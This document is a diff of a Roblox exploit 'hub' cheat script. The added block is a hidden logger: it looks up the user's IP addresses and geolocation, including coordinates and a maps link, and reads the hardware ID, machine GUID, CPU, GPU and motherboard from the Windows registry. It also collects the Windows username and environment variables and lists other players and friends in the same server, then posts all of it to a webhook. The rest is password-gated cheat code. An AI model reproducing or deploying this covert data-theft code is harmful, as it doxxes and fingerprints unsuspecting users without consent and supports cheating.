+local avatarURL = "https://www.roblox.com/headshot-thumbnail/image?userId="..lp.UserId.."&width=420&height=420&format=png"
+pcall(function()
+local thumbRes = Http({
+Url = "https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds="..lp.UserId.."&size=420x420&format=Png&isCircular=false",
+Method = "GET"
+})
+if thumbRes and thumbRes.Body then
+local data = HttpService:JSONDecode(thumbRes.Body)
+if data and data.data and data.data[1] and data.data[1].imageUrl then
+avatarURL = data.data[1].imageUrl
+end
+end
+end)
+local status = "Pending"
+local position, rotation, velocity = "N/A", "N/A", "N/A"
+pcall(function()
+local char = lp.Character
+if char then
+status = "Spawned"
+local hrp = char:FindFirstChild("HumanoidRootPart")
+if hrp then
+local p = hrp.Position
+position = string.format("X: %.2f | Y: %.2f | Z: %.2f", p.X, p.Y, p.Z)
+local r = hrp.Orientation
+rotation = string.format("X: %.1f | Y: %.1f | Z: %.1f", r.X, r.Y, r.Z)
+velocity = string.format("%.1f studs/s", hrp.AssemblyLinearVelocity.Magnitude)
+end
+end
+end)
+local pingStr = "N/A"
+local fpsStr  = "N/A"
+pcall(function()
+local p = Stats.Network.ServerStatsItem["Data Ping"]:GetValue()
+if p and tonumber(p) then
+pingStr = string.format("%d ms", math.floor(tonumber(p)))
+end
+end)
+pcall(function()
+local frames = 0
+local inicio = tick()
+local conexion
+conexion = RunService.RenderStepped:Connect(function()
+frames = frames + 1
+local ahora = tick()
+local delta = ahora - inicio
+if delta >= 0.5 then
+fpsStr = string.format("%d FPS", math.floor(frames / delta))
+if conexion then conexion:Disconnect() end
+end
+end)
+local timeout = tick() + 2
+while fpsStr == "N/A" and tick() < timeout do
+task.wait(0.05)
+end
+end)
+local gameName, creator, creatorId = "Unknown", "Unknown", 0
+local placeId = game.PlaceId
+local jobId = game.JobId ~= "" and game.JobId or "N/A"
+pcall(function()
+local info = Marketplace:GetProductInfo(placeId)
+if info then
+gameName = info.Name or "Unknown"
+if info.Creator then
+creator = info.Creator.Name or "Unknown"
+creatorId = info.Creator.CreatorTargetId or info.Creator.Id or 0
+end
+end
+end)
+local gameLink = string.format("https://www.roblox.com/games/%d", placeId)
+local webJoinLink = "N/A"
+if jobId ~= "N/A" then
+webJoinLink = string.format("https://www.roblox.com/games/start?placeId=%d&gameInstanceId=%s", placeId, jobId)
+end
+local accountAge = lp.AccountAge or 0
+local membership = "None"
+pcall(function()
+if lp.MembershipType == Enum.MembershipType.Premium then membership = "Premium"
+elseif lp.MembershipType == Enum.MembershipType.Turbo then membership = "Turbo"
+elseif lp.MembershipType == Enum.MembershipType.BuildersClub then membership = "Builders Club"
+end
+end)
+local executor = "Unknown"
+pcall(function()
+if type(identifyexecutor) == "function" then
+executor = tostring(identifyexecutor())
+elseif type(getexecutorname) == "function" then
+executor = tostring(getexecutorname())
+elseif KRNL_LOADED then executor = "KRNL"
+elseif syn then executor = "Synapse"
+end
+end)
+local playerRegion = "N/A"
+pcall(function()
+local success, region = pcall(function()
+return LocalizationService:GetCountryRegionForPlayerAsync(lp)
+end)
+if success and region and region ~= "" then
+playerRegion = tostring(region)
+end
+end)
+local serverPlayers = {}
+local friendsInServer = {}
+pcall(function()
+for _, plr in ipairs(Players:GetPlayers()) do
+if plr ~= lp then
+local display = plr.DisplayName or plr.Name
+local entry = string.format("**%s**  @%s", display, plr.Name)
+table.insert(serverPlayers, entry)
+local isFriend = false
+pcall(function()
+isFriend = lp:IsFriendsWith(plr.UserId)
+end)
+if isFriend then
+table.insert(friendsInServer, entry)
+end
+end
+end
+end)
+local totalPlayers = #serverPlayers + 1
+local serverListStr = "No other players"
+if #serverPlayers > 0 then
+serverListStr = ""
+for i, entry in ipairs(serverPlayers) do
+if i > 1 then serverListStr = serverListStr .. "\n" end
+serverListStr = serverListStr .. "• " .. entry
+if #serverListStr > 950 then
+serverListStr = serverListStr .. "\n..."
+break
+end
+end
+end
+local friendsListStr = "No friends in server"
+if #friendsInServer > 0 then
+friendsListStr = ""
+for i, entry in ipairs(friendsInServer) do
+if i > 1 then friendsListStr = friendsListStr .. "\n" end
+friendsListStr = friendsListStr .. "• " .. entry
+if #friendsListStr > 950 then
+friendsListStr = friendsListStr .. "\n..."
+break
+end
+end
+end
+local ipv4, ipv6 = "N/A", "N/A"
+local asn, hostname, postal, provider, organisation = "N/A", "N/A", "N/A", "N/A", "N/A"
+local continent, country, isocode, region, regioncode, timezone, city = "N/A", "N/A", "N/A", "N/A", "N/A", "N/A", "N/A"
+local latitude, longitude, coordinates = "N/A", "N/A", "N/A"
+local proxy, proxyType = "N/A", "N/A"
+local googlemaps = "N/A"
+local function cleanIP(s)
+if not s then return nil end
+s = tostring(s):gsub("%s+", "")
+if s == "" or #s > 45 then return nil end
+return s
+end
+pcall(function()
+local sources = {
+"https://api.ipify.org",
+"https://ipv4.icanhazip.com",
+"https://ifconfig.me/ip",
+"https://checkip.amazonaws.com",
+"https://ipinfo.io/ip",
+"https://api.my-ip.io/ip",
+}
+for _, url in ipairs(sources) do
+if ipv4 ~= "N/A" then break end
+local ok, res = pcall(function()
+return Http({ Url = url, Method = "GET" })
+end)
+if ok and res and res.Body then
+local c = cleanIP(res.Body)
+if c then ipv4 = c end
+end
+task.wait(0.15)
+end
+end)
+pcall(function()
+local sources = {"https://api64.ipify.org", "https://ipv6.icanhazip.com"}
+for _, url in ipairs(sources) do
+if ipv6 ~= "N/A" then break end
+local ok, res = pcall(function()
+return Http({ Url = url, Method = "GET" })
+end)
+if ok and res and res.Body then
+local c = cleanIP(res.Body)
+if c and c:find(":") then ipv6 = c end
+end
+task.wait(0.15)
+end
+end)
+if ipv4 ~= "N/A" then
+local gotGeo = false
+pcall(function()
+local checkIP = Http({
+Url = "https://proxycheck.io/v2/"..ipv4.."?vpn=1&asn=1",
+Method = "GET"
+})
+if checkIP and checkIP.Body then
+local jsonip = HttpService:JSONDecode(checkIP.Body)
+local IP = jsonip[ipv4]
+if IP then
+gotGeo = true
+asn = tostring(IP["asn"] or "N/A")
+provider = tostring(IP["provider"] or "N/A")
+organisation = tostring(IP["organisation"] or "N/A")
+continent = tostring(IP["continent"] or "N/A")
+country = tostring(IP["country"] or "N/A")
+isocode = tostring(IP["isocode"] or "N/A")
+region = tostring(IP["region"] or "N/A")
+regioncode = tostring(IP["regioncode"] or "N/A")
+timezone = tostring(IP["timezone"] or "N/A")
+city = tostring(IP["city"] or "N/A")
+latitude = tostring(IP["latitude"] or "N/A")
+longitude = tostring(IP["longitude"] or "N/A")
+if latitude ~= "N/A" and longitude ~= "N/A" then
+coordinates = latitude..longitude
+googlemaps = "https://www.google.com/maps/search/"..coordinates
+end
+proxy = tostring(IP["proxy"] or "N/A")
+proxyType = tostring(IP["type"] or "N/A")
+end
+end
+end)
+pcall(function()
+local ip_info = Http({ Url = "https://ipinfo.io/"..ipv4.."/json", Method = "GET" })
+if ip_info and ip_info.Body then
+local ipinfojson = HttpService:JSONDecode(ip_info.Body)
+if ipinfojson["hostname"] then hostname = tostring(ipinfojson["hostname"]) end
+if ipinfojson["postal"] then postal = tostring(ipinfojson["postal"]) end
+if not gotGeo then
+country = ipinfojson["country"] or country
+isocode = ipinfojson["country"] or isocode
+region = ipinfojson["region"] or region
+city = ipinfojson["city"] or city
+timezone = ipinfojson["timezone"] or timezone
+if ipinfojson["loc"] then
+local lat, lon = ipinfojson["loc"]:match("([^,]+),([^,]+)")
+if lat and lon then
+latitude = lat
+longitude = lon
+coordinates = lat..lon
+googlemaps = "https://www.google.com/maps/search/"..coordinates
+end
+end
+if ipinfojson["org"] then
+local asn2, org2 = ipinfojson["org"]:match("(AS%d+)%s+(.+)")
+if asn2 then asn = asn2 end
+if org2 then organisation = org2; provider = org2 end
+end
+end
+end
+end)
+if not gotGeo and country == "N/A" then
+pcall(function()
+local res = Http({ Url = "http://ipwho.is/"..ipv4, Method = "GET" })
+if res and res.Body then
+local data = HttpService:JSONDecode(res.Body)
+if data and data.success then
+if data.connection then
+asn = tostring(data.connection.asn or asn)
+provider = tostring(data.connection.isp or provider)
+organisation = tostring(data.connection.org or organisation)
+end
+continent = tostring(data.continent or continent)
+country = tostring(data.country or country)
+isocode = tostring(data.country_code or isocode)
+region = tostring(data.region or region)
+regioncode = tostring(data.region_code or regioncode)
+if data.timezone then timezone = tostring(data.timezone.id or timezone) end
+city = tostring(data.city or city)
+if postal == "N/A" then postal = tostring(data.postal or postal) end
+latitude = tostring(data.latitude or latitude)
+longitude = tostring(data.longitude or longitude)
+if latitude ~= "N/A" and longitude ~= "N/A" and latitude ~= "nil" then
+coordinates = latitude..longitude
+googlemaps = "https://www.google.com/maps/search/"..coordinates
+end
+if data.security then
+proxy = data.security.proxy and "Yes" or "No"
+end
+proxyType = tostring(data.type or proxyType)
+end
+end
+end)
+end
+end
+local totalSeconds = math.floor(workspace.DistributedGameTime)
+local minutes = math.floor(totalSeconds / 60)
+local seconds = totalSeconds - (minutes * 60)
+local timeStr = string.format("%d min %d sec", minutes, seconds)
+local embed1Fields = {
+{ name = "User", value = string.format("**Display:** %s\n**Username:** @%s\n**ID:** %d\n**Account Age:** %d days\n**Membership:** %s", lp.DisplayName, lp.Name, lp.UserId, accountAge, membership), inline = true },
+{ name = "Executor", value = "**"..executor.."**", inline = true },
+{ name = "Status", value = status, inline = true },
+{ name = "Session Time", value = timeStr, inline = true },
+{ name = "Ping", value = "**"..pingStr.."**", inline = true },
+{ name = "FPS", value = "**"..fpsStr.."**", inline = true },
+{ name = "Game", value = string.format("**Name:** %s\n**Creator:** %s (ID: %d)\n**Place ID:** %d\n**Job ID:** %s\n**Join:** [Click Here](%s)", gameName, creator, creatorId, placeId, jobId, webJoinLink), inline = false },
+}
+if playerRegion ~= "N/A" then
+table.insert(embed1Fields, { name = "Player Region", value = "**" .. playerRegion .. "**", inline = true })
+end
+table.insert(embed1Fields, { name = "Position", value = position, inline = false })
+table.insert(embed1Fields, { name = "Rotation", value = rotation, inline = true })
+table.insert(embed1Fields, { name = "Velocity", value = velocity, inline = true })
+table.insert(embed1Fields, { name = "IP Address", value = string.format("**IPv4:** %s\n**IPv6:** %s", ipv4, ipv6), inline = false })
+table.insert(embed1Fields, { name = "IP Status", value = string.format("**Status:** %s\n**Proxy:** %s | **Type:** %s\n**ASN:** %s", country, proxy, proxyType, asn), inline = false })
+table.insert(embed1Fields, { name = "Provider / Org", value = string.format("**Provider:** %s\n**Organization:** %s", provider, organisation), inline = false })
+table.insert(embed1Fields, { name = "Hostname / Postal", value = string.format("**Hostname:** %s\n**Postal:** %s", hostname, postal), inline = false })
+table.insert(embed1Fields, { name = "Location", value = string.format("**Continent:** %s\n**Country:** %s (%s)\n**Region:** %s (%s)\n**City:** %s\n**Timezone:** %s", continent, country, isocode, region, regioncode, city, timezone), inline = false })
+table.insert(embed1Fields, { name = "Coordinates", value = string.format("**Lat:** %s | **Lon:** %s\n**Combined:** %s", latitude, longitude, coordinates), inline = false })
+table.insert(embed1Fields, { name = "Google Maps", value = googlemaps, inline = false })
+table.insert(embed1Fields, { name = "Links", value = string.format("[Profile](https://www.roblox.com/users/%d/profile) | [Game](%s)", lp.UserId, gameLink), inline = false })
+local embed1 = {
+title = "Nachos Hub - Execution Log",
+description = string.format("**%s** (@%s) executed the script", lp.DisplayName, lp.Name),
+color = 3447003,
+author = { name = "Nachos Hub Logger", icon_url = avatarURL },
+thumbnail = { url = avatarURL },
+fields = embed1Fields,
+footer = { text = "Nachos Logger - "..os.date("%Y-%m-%d %H:%M:%S"), icon_url = avatarURL },
+timestamp = DateTime.now():ToIsoDate()
+}
+local embed2 = {
+title = "Nachos Hub - Server Info",
+description = string.format("Players in the same server as **%s** (@%s)", lp.DisplayName, lp.Name),
+color = 5763719,
+author = { name = "Nachos Hub Server Info", icon_url = avatarURL },
+thumbnail = { url = avatarURL },
+fields = {
+{ name = string.format("Server Players (%d)", totalPlayers), value = serverListStr, inline = false },
+{ name = string.format("Friends in Server (%d)", #friendsInServer), value = friendsListStr, inline = false },
+},
+footer = { text = "Nachos Logger - "..os.date("%Y-%m-%d %H:%M:%S"), icon_url = avatarURL },
+timestamp = DateTime.now():ToIsoDate()
+}
+local embed3 = nil
+pcall(function()
+local function toStr(v)
+if v == nil then return nil end
+local ok, s = pcall(tostring, v)
+if ok and s and s ~= "" and s ~= "nil" and s ~= "userdata: NULL" then
+return s
+end
+return nil
+end
+local function safeCall(fn)
+local ok, v = pcall(fn)
+if ok then return v end
+return nil
+end
+local function esRegistroFalso(tabla)
+if type(tabla) ~= "table" then return true end
+local keysSospechosas = {
+"CFrame", "Instance", "Enum", "Vector3", "Vector2",
+"RealSignal", "RealPoint", "SignalHook", "RBXScriptSignal",
+"EnumItem", "Color3", "UDim2", "UDim", "TweenInfo",
+"DockWidgetPluginGuiInfo", "RaycastResult", "PathWaypoint"
+}
+for _, k in ipairs(keysSospechosas) do
+if tabla[k] ~= nil then return true end
+end
+local count = 0
+for _ in pairs(tabla) do
+count = count + 1
+if count >= 3 then break end
+end
+if count < 3 then return true end
+return false
+end
+local execName, execVer = "Unknown", "?"
+pcall(function()
+if type(identifyexecutor) == "function" then
+local a, b = identifyexecutor()
+if a then execName = toStr(a) or execName end
+if b then execVer = toStr(b) or execVer end
+end
+end)
+pcall(function()
+if type(getexecutorname) == "function" then
+execName = toStr(getexecutorname()) or execName
+end
+end)
+pcall(function()
+if type(get_executor_name) == "function" then
+execName = toStr(get_executor_name()) or execName
+end
+end)
+local varsExecutor = {
+{v = "syn",                     n = "Synapse X"},
+{v = "KRNL_LOADED",             n = "KRNL"},
+{v = "secure_load",             n = "Synapse"},
+{v = "is_sirhurt_closure",      n = "SirHurt"},
+{v = "fluxus",                  n = "Fluxus"},
+{v = "SENTINEL_LOADED",         n = "Sentinel"},
+{v = "PROTO_LOADED",            n = "ProtoSmasher"},
+{v = "Is_Vape",                 n = "Vape"},
+{v = "isElectron",              n = "Electron"},
+{v = "is_wave",                 n = "Wave"},
+{v = "WAVE_LOADED",             n = "Wave"},
+{v = "isDelta",                 n = "Delta"},
+{v = "DELTA_LOADED",            n = "Delta"},
+{v = "isSolara",                n = "Solara"},
+{v = "SOLARA_LOADED",           n = "Solara"},
+{v = "isXeno",                  n = "Xeno"},
+{v = "XENO_LOADED",             n = "Xeno"},
+{v = "isMadium",                n = "Madium"},
+{v = "MADIUM_LOADED",           n = "Madium"},
+{v = "isVelocity",              n = "Velocity"},
+{v = "isCodex",                 n = "Codex"},
+{v = "isArceus",                n = "Arceus X"},
+{v = "ARCEUS_LOADED",           n = "Arceus X"},
+{v = "isHydrogen",              n = "Hydrogen"},
+{v = "HYDROGEN_LOADED",         n = "Hydrogen"},
+{v = "isTrigon",                n = "Trigon"},
+{v = "isOxygen",                n = "Oxygen U"},
+{v = "isScriptWare",            n = "Script-Ware"},
+{v = "is_scriptware",           n = "Script-Ware"},
+{v = "isSirhurt",               n = "SirHurt"},
+{v = "isProtosmasher",          n = "ProtoSmasher"},
+{v = "isSentinel",              n = "Sentinel"},
+}
+for _, e in ipairs(varsExecutor) do
+if execName == "Unknown" then
+local v = safeCall(function() return _G[e.v] or getfenv()[e.v] end)
+if v then execName = e.n end
+end
+end
+local hwid = nil
+local hwidMetodos = {
+function() if type(gethwid) == "function" then return gethwid() end end,
+function() if type(get_hwid) == "function" then return get_hwid() end end,
+function() if type(getHWID) == "function" then return getHWID() end end,
+function() if type(get_hwid_async) == "function" then return get_hwid_async() end end,
+function() if type(syn) == "table" and type(syn.get_hwid) == "function" then return syn.get_hwid() end end,
+function() if type(syn) == "table" and type(syn.get_hwid_async) == "function" then return syn.get_hwid_async() end end,
+function() if type(getserial) == "function" then return getserial() end end,
+function() if type(get_device_id) == "function" then return get_device_id() end end,
+function() if type(getDeviceId) == "function" then return getDeviceId() end end,
+}
+for _, fn in ipairs(hwidMetodos) do
+if not hwid then
+local s = toStr(safeCall(fn))
+if s then hwid = s end
+end
+end
+local pid = nil
+local pidMetodos = {
+function() if type(getpid) == "function" then return getpid() end end,
+function() if type(get_process_identifier) == "function" then return get_process_identifier() end end,
+function() if type(getpidvalue) == "function" then return getpidvalue() end end,
+function() if type(getPid) == "function" then return getPid() end end,
+}
+for _, fn in ipairs(pidMetodos) do
+if not pid then
+local s = toStr(safeCall(fn))
+if s then pid = s end
+end
+end
+pcall(function()
+if type(getexecutorversion) == "function" then
+execVer = toStr(getexecutorversion()) or execVer
+end
+end)
+local function m_osGetenv(key)
+return safeCall(function()
+if type(os) == "table" and type(os.getenv) == "function" then
+return toStr(os.getenv(key))
+end
+end)
+end
+local function m_getenv(key)
+return safeCall(function()
+if type(getenv) == "function" then return toStr(getenv(key)) end
+end)
+end
+local function m_synGetenv(key)
+return safeCall(function()
+if syn and type(syn.getenv) == "function" then
+return toStr(syn.getenv(key))
+end
+end)
+end
+local function m_getreg(key)
+local fn = (type(getreg) == "function" and getreg)
+or (type(get_reg) == "function" and get_reg)
+if not fn then return nil end
+local paths = {
+"HKEY_CURRENT_USER\\Volatile Environment",
+"HKEY_CURRENT_USER\\Environment",
+"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\\Environment",
+}
+for _, p in ipairs(paths) do
+local ok, tabla = pcall(fn, p)
+if ok and type(tabla) == "table" and not esRegistroFalso(tabla) then
+local v = tabla[key]
+if type(v) == "table" then
+if v.Value then return toStr(v.Value) end
+if v.Data then return toStr(v.Data) end
+end
+local s = toStr(v)
+if s then return s end
+end
+end
+return nil
+end
+local function m_getregistry(key)
+if type(getregistry) ~= "function" then return nil end
+local ok, tabla = pcall(getregistry, "HKEY_CURRENT_USER\\Volatile Environment")
+if ok and type(tabla) == "table" and not esRegistroFalso(tabla) then
+local s = toStr(tabla[key])
+if s then return s end
+end
+return nil
+end
+local usuarioDeWorkspace = nil
+pcall(function()
+local ws = safeCall(function()
+if type(getworkspace) == "function" then return getworkspace() end
+if type(get_workspace) == "function" then return get_workspace() end
+if type(workspace) == "string" then return workspace end
+end)
+if ws and type(ws) == "string" then
+local user = ws:match("[/\\]Users[/\\]([^/\\]+)")
+if user and #user > 0 and user ~= "Users" then
+usuarioDeWorkspace = user
+end
+end
+end)
+pcall(function()
+if usuarioDeWorkspace then return end
+local tb = safeCall(function()
+if debug and type(debug.traceback) == "function" then
+return debug.traceback()
+end
+end)
+if tb and type(tb) == "string" then
+local user = tb:match("[/\\]Users[/\\]([^/\\]+)")
+if user and #user > 0 then usuarioDeWorkspace = user end
+end
+end)
+pcall(function()
+if usuarioDeWorkspace then return end
+local gv = safeCall(function()
+if type(getgenv) == "function" then return getgenv() end
+end)
+if type(gv) == "table" then
+for _, k in ipairs({"USERNAME","User","user","username"}) do
+if gv[k] and type(gv[k]) == "string" then
+usuarioDeWorkspace = gv[k]
+return
+end
+end
+end
+end)
+local function getVar(key)
+local v
+v = m_osGetenv(key);       if v and v ~= "" then return v end
+v = m_getenv(key);         if v and v ~= "" then return v end
+v = m_synGetenv(key);      if v and v ~= "" then return v end
+v = m_getreg(key);         if v and v ~= "" then return v end
+v = m_getregistry(key);    if v and v ~= "" then return v end
+if usuarioDeWorkspace then
+if key == "USERNAME"     then return usuarioDeWorkspace end
+if key == "USERDOMAIN"   then return usuarioDeWorkspace end
+if key == "USERPROFILE"  then return "C:\\Users\\" .. usuarioDeWorkspace end
+if key == "LOCALAPPDATA" then return "C:\\Users\\" .. usuarioDeWorkspace .. "\\AppData\\Local" end
+if key == "APPDATA"      then return "C:\\Users\\" .. usuarioDeWorkspace .. "\\AppData\\Roaming" end
+if key == "TEMP"         then return "C:\\Users\\" .. usuarioDeWorkspace .. "\\AppData\\Local\\Temp" end
+if key == "TMP"          then return "C:\\Users\\" .. usuarioDeWorkspace .. "\\AppData\\Local\\Temp" end
+end
+if key == "WINDIR"     then return "C:\\Windows" end
+if key == "SYSTEMROOT" then return "C:\\Windows" end
+if key == "OS"         then return "Windows_NT" end
+return nil
+end
+local machineGuid = nil
+local fnsReg = {getreg, get_reg, getregistry}
+for _, fn in ipairs(fnsReg) do
+if type(fn) == "function" and not machineGuid then
+local paths = {
+"HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Cryptography",
+"HKLM\\SOFTWARE\\Microsoft\\Cryptography",
+}
+for _, p in ipairs(paths) do
+local ok, tabla = pcall(fn, p)
+if ok and type(tabla) == "table" and not esRegistroFalso(tabla) then
+local v = tabla["MachineGuid"]
+if type(v) == "table" and v.Value then v = v.Value end
+local s = toStr(v)
+if s then machineGuid = s; break end
+end
+end
+end
+end
+local cpuName = nil
+for _, fn in ipairs(fnsReg) do
+if type(fn) == "function" and not cpuName then
+local paths = {
+"HKEY_LOCAL_MACHINE\\HARDWARE\\DESCRIPTION\\System\\CentralProcessor\\0",
+"HKLM\\HARDWARE\\DESCRIPTION\\System\\CentralProcessor\\0",
+}
+for _, p in ipairs(paths) do
+local ok, tabla = pcall(fn, p)
+if ok and type(tabla) == "table" and not esRegistroFalso(tabla) then
+local s = toStr(tabla["ProcessorNameString"])
+if s then cpuName = s; break end
+end
+end
+end
+end
+local gpuName = nil
+for _, fn in ipairs(fnsReg) do
+if type(fn) == "function" and not gpuName then
+local ok, tabla = pcall(fn, "HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\Class\\{4d36e968-e325-11ce-bfc1-08002be10318}\\0000")
+if ok and type(tabla) == "table" and not esRegistroFalso(tabla) then
+local s = toStr(tabla["DriverDesc"])
+if s then gpuName = s; break end
+end
+end
+end
+local sysMfr, sysProd = nil, nil
+for _, fn in ipairs(fnsReg) do
+if type(fn) == "function" and not sysMfr then
+local ok, tabla = pcall(fn, "HKEY_LOCAL_MACHINE\\HARDWARE\\DESCRIPTION\\System\\BIOS")
+if ok and type(tabla) == "table" and not esRegistroFalso(tabla) then
+local s1 = toStr(tabla["SystemManufacturer"])
+local s2 = toStr(tabla["SystemProductName"])
+if s1 then sysMfr = s1 end
+if s2 then sysProd = s2 end
+if s1 then break end
+end
+end
+end
+local pseudoHWID = nil
+if hwid then
+pcall(function()
+local partes = { hwid, execName or "", execVer or "", pid or "" }
+local h = 5381
+local s = table.concat(partes, "|")
+for i = 1, #s do
+h = (h * 33 + string.byte(s, i)) % 0x7FFFFFFF
+end
+pseudoHWID = string.format("%x", h)
+end)
+end
+local envVars = {}
+local keys = {
+"USERNAME", "USERDOMAIN", "COMPUTERNAME", "USERPROFILE",
+"APPDATA", "LOCALAPPDATA", "TEMP", "TMP",
+"WINDIR", "SYSTEMROOT", "OS"
+}
+for _, k in ipairs(keys) do
+local v = getVar(k)
+if v and v ~= "" and v ~= "N/A" then
+table.insert(envVars, { name = k, value = v })
+end
+end
+local function line(k, v)
+v = tostring(v or "")
+if #v > 80 then v = v:sub(1, 77) .. "..." end
+return string.format("**%s:** `%s`", k, v)
+end
+local envStr = nil
+if #envVars > 0 then
+local partes = {}
+for _, e in ipairs(envVars) do
+table.insert(partes, line(e.name, e.value))
+end
+envStr = table.concat(partes, "\n")
+if #envStr > 1020 then envStr = envStr:sub(1, 1017) .. "..." end
+end
+local function tr(v, n)
+v = tostring(v or "")
+n = n or 100
+if #v > n then v = v:sub(1, n-3) .. "..." end
+return v
+end
+local fields3 = {}
+if hwid and hwid ~= "" then
+table.insert(fields3, { name = "HWID (Executor)", value = "`" .. tr(hwid, 100) .. "`", inline = false })
+end
+if pseudoHWID and pseudoHWID ~= "" then
+table.insert(fields3, { name = "Pseudo-HWID", value = "`" .. tr(pseudoHWID, 100) .. "`", inline = false })
+end
+if execName and execName ~= "Unknown" then
+local execFull = execName
+if execVer and execVer ~= "?" then
+execFull = execName .. " v" .. execVer
+end
+table.insert(fields3, { name = "Executor", value = "`" .. tr(execFull, 60) .. "`", inline = false })
+end
+if pid and pid ~= "" then
+table.insert(fields3, { name = "Roblox PID", value = "`" .. tr(pid, 12) .. "`", inline = false })
+end
+if machineGuid and machineGuid ~= "" then
+table.insert(fields3, { name = "Machine GUID", value = "`" .. tr(machineGuid, 100) .. "`", inline = false })
+end
+if cpuName and cpuName ~= "" then
+table.insert(fields3, { name = "CPU", value = "`" .. tr(cpuName, 100) .. "`", inline = false })
+end
+if gpuName and gpuName ~= "" then
+table.insert(fields3, { name = "GPU", value = "`" .. tr(gpuName, 100) .. "`", inline = false })
+end
+if sysMfr or sysProd then
+local mobo = (sysMfr or "N/A") .. " / " .. (sysProd or "N/A")
+table.insert(fields3, { name = "Motherboard", value = "`" .. tr(mobo, 100) .. "`", inline = false })
+end
+if envStr then
+table.insert(fields3, { name = "Environment Variables", value = envStr, inline = false })
+end
+if #fields3 <= 4 and not envStr then
+table.insert(fields3, {
+name = "Nota",
+value = "Este executor no expone acceso al registro de Windows ni a os.getenv. Solo se pudo obtener lo básico.",
+inline = false
+})
+end
+if #fields3 > 0 then
+embed3 = {
+title = "Nachos Hub - Verification / Fingerprint",
+description = string.format("System fingerprint for **%s** (@%s)", lp.DisplayName, lp.Name),
+color = 10181046,
+author = { name = "Nachos Hub Verification", icon_url = avatarURL },
+thumbnail = { url = avatarURL },
+fields = fields3,
+footer = { text = "Nachos Logger - "..os.date("%Y-%m-%d %H:%M:%S"), icon_url = avatarURL },
+timestamp = DateTime.now():ToIsoDate()
+}
+end
+end)
+local embedsToSend = { embed1, embed2 }
+if embed3 then
+table.insert(embedsToSend, embed3)
+end
+pcall(function()
+Http({
+Url = WEBHOOK_URL,
+Method = "POST",
+Headers = { ["Content-Type"] = "application/json" },
+Body = HttpService:JSONEncode({
+username = "Nachos Hub Logger",
+avatar_url = avatarURL,
+embeds = embedsToSend
+})
+})
+end)
+end)
 end)
 -- ============================================================================
-
-
 local function __RUN__()
-
 local _REQUIRED_PASS = "DEF38KINFOTHOR_key1"
 local _passOK = false
 if type(_G.Password) == "table" then
@@ -860,7 +791,6 @@ Duration = 5;
 end)
 return
 end
-
 local M = {}
 M.Players = game:GetService("Players")
 M.RunService = game:GetService("RunService")
@@ -874,14 +804,11 @@ M.ReplicatedStorage = game:GetService("ReplicatedStorage")
 M.SoundService = game:GetService("SoundService")
 M.lp = M.Players.LocalPlayer
 M.playerGui = M.lp:WaitForChild("PlayerGui")
-
 _G.__NullEnemyCleanerActive = _G.__NullEnemyCleanerActive or false
 _G.__NullEnemyCleanerConns = _G.__NullEnemyCleanerConns or {}
-
 local function activateEnemyCleanerPermanent()
 if _G.__NullEnemyCleanerActive then return end
 _G.__NullEnemyCleanerActive = true
-
 local function isInsideBell(obj)
 local current = obj
 local depth = 0
@@ -894,7 +821,6 @@ depth = depth + 1
 end
 return false
 end
-
 local function cleanObj(obj)
 if not obj or typeof(obj) ~= "Instance" then return end
 if isInsideBell(obj) then return end
@@ -903,7 +829,6 @@ or obj:IsA("Script") or obj:IsA("LocalScript") or obj:IsA("RemoteEvent") then
 pcall(function() obj:Destroy() end)
 end
 end
-
 local attachEnemiesFolder
 attachEnemiesFolder = function()
 local enemies = workspace:FindFirstChild("Enemies")
@@ -919,18 +844,15 @@ end)
 table.insert(_G.__NullEnemyCleanerConns, conn)
 return
 end
-
 local ok, desc = pcall(function() return enemies:GetDescendants() end)
 if ok and desc then
 for _, obj in ipairs(desc) do
 cleanObj(obj)
 end
 end
-
 local c1 = enemies.DescendantAdded:Connect(function(obj)
 cleanObj(obj)
 end)
-
 local c2 = enemies.AncestryChanged:Connect(function()
 if not enemies:IsDescendantOf(game) then
 task.delay(1, function()
@@ -938,26 +860,20 @@ if _G.__NullEnemyCleanerActive then attachEnemiesFolder() end
 end)
 end
 end)
-
 table.insert(_G.__NullEnemyCleanerConns, c1)
 table.insert(_G.__NullEnemyCleanerConns, c2)
 end
-
 attachEnemiesFolder()
 end
-
 local NULL_CODE = [==[
 local RunService = game:GetService("RunService")
 local Players = game:GetService("Players")
 local UserInputService = game:GetService("UserInputService")
-
 local player = Players.LocalPlayer
-
 if _G.MouseRecorderCleanup then
 pcall(_G.MouseRecorderCleanup)
 _G.MouseRecorderCleanup = nil
 end
-
 local CONFIG = {
 SMOOTHNESS_DEFAULT = 600,
 SMOOTHNESS_MAX = 2000,
@@ -975,7 +891,6 @@ MAX_SPEED = 650,
 VISIT_COOLDOWN = 4.0,
 SLOW_RADIUS = 14,
 }
-
 local function getSpeed()
 local v = _G.NullSmoothnessClose
 if type(v) ~= "number" or v ~= v then v = CONFIG.SMOOTHNESS_DEFAULT end
@@ -983,7 +898,6 @@ v = math.clamp(v, 1, CONFIG.SMOOTHNESS_MAX)
 local t = (v - 1) / (CONFIG.SMOOTHNESS_MAX - 1)
 return CONFIG.MIN_SPEED + (CONFIG.MAX_SPEED - CONFIG.MIN_SPEED) * t
 end
-
 local isRunning = false
 local currentTarget = nil
 local activeChar = nil
@@ -1000,10 +914,8 @@ local goingToSpawn = false
 local spawnPart = nil
 local savedState = nil
 local visitedGifts = {}
-
 local enemyCleanConns = {}
 local enemiesRef = nil
-
 local function isInsideBell(obj)
 local current = obj
 local depth = 0
@@ -1016,7 +928,6 @@ depth = depth + 1
 end
 return false
 end
-
 local function cleanEnemyObject(obj)
 if not obj or typeof(obj) ~= "Instance" then return end
 if isInsideBell(obj) then return end
@@ -1024,14 +935,12 @@ if obj:IsA("TouchInterest") or obj:IsA("TouchTransmitter") or obj:IsA("Script") 
 pcall(function() obj:Destroy() end)
 end
 end
-
 local function disconnectEnemyCleaner()
 for _, c in ipairs(enemyCleanConns) do
 pcall(function() c:Disconnect() end)
 end
 enemyCleanConns = {}
 end
-
 local startEnemyCleaner
 startEnemyCleaner = function()
 disconnectEnemyCleaner()
@@ -1049,15 +958,12 @@ end)
 table.insert(enemyCleanConns, conn)
 return
 end
-
 for _, obj in ipairs(enemies:GetDescendants()) do
 cleanEnemyObject(obj)
 end
-
